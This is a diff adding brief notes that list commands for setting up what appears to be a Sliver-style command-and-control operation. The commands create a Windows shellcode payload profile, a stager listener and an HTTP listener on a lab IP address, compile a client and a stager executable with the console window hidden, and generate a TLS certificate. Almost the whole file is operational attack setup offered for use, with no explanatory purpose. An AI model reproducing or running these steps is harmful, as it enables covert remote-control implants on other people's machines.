@@ -1,0 +1,18 @@
+
+Create payload profile(This PORT is for server and payload)
+profiles new --http http://192.168.56.1:8888 --format shellcode win-stager
+
+Create stager listener(This PORT is for server and stager)
+stage-listener --url http://192.168.56.1:8080 --profile win-stager --prepend-size
+
+Create listener for the payload(Match with the profiles)
+http --lhost 192.168.56.1 --lport 8888
+
+Compile the client
+x86_64-w64-mingw32-gcc client.c -o client.exe -lwinhttp -s -Os -Wl,--subsystem,windows
+
+Compile the stager
+x86_64-w64-mingw32-gcc stager.c -o stager.exe -lwinhttp -s -Os
+
+Create https certificate
+openssl req -x509 -newkey rsa:2048 -nodes -keyout key.pem -out cert.pem -days 365
